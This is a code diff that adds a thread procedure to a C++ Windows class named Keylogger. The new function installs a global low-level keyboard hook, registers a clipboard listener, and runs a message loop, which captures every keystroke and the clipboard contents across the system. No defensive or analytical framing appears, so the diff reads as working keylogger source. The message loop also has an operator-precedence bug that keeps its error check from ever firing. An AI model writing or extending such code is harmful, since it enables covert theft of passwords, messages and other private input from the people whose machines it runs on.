@@ -67,6 +67,39 @@ LRESULT CALLBACK Keylogger::KBHook(int code, WPARAM wParam, LPARAM lParam) {
     return CallNextHookEx(NULL, code, wParam, lParam);
 }
 
+void Keylogger::KBHookThreadProc() {
+    HHOOK hKeyboardHook = SetWindowsHookEx(
+        WH_KEYBOARD_LL,
+        KBHook,
+        GetModuleHandle(NULL),
+        0
+    );
+
+    if (hKeyboardHook == NULL) {
+        std::cerr << "Kb Hook Installation Failed: " << GetLastError() << std::endl;
+        return;
+    }
+
+    HWND hwnd = CreateCbWindow();
+    AddClipboardFormatListener(hwnd);
+
+    std::cout << "GetMessageLoop() reached" << std::endl;
+    MSG msg;
+    BOOL bRet;
+    while (bRet = GetMessage(&msg, NULL, 0, 0) != 0) {
+        if (bRet == -1) {
+            std::cerr << "GetMessage failed: " << GetLastError() << std::endl;
+            break;
+        } else {
+            TranslateMessage(&msg);
+            DispatchMessage(&msg);
+        }
+    }
+
+    UnhookWindowsHookEx(hKeyboardHook);
+    RemoveClipboardFormatListener(hwnd);
+}
+
 std::wstring Keylogger::GetClipboardText() {
     if (!OpenClipboard(nullptr)) {
         return L"";
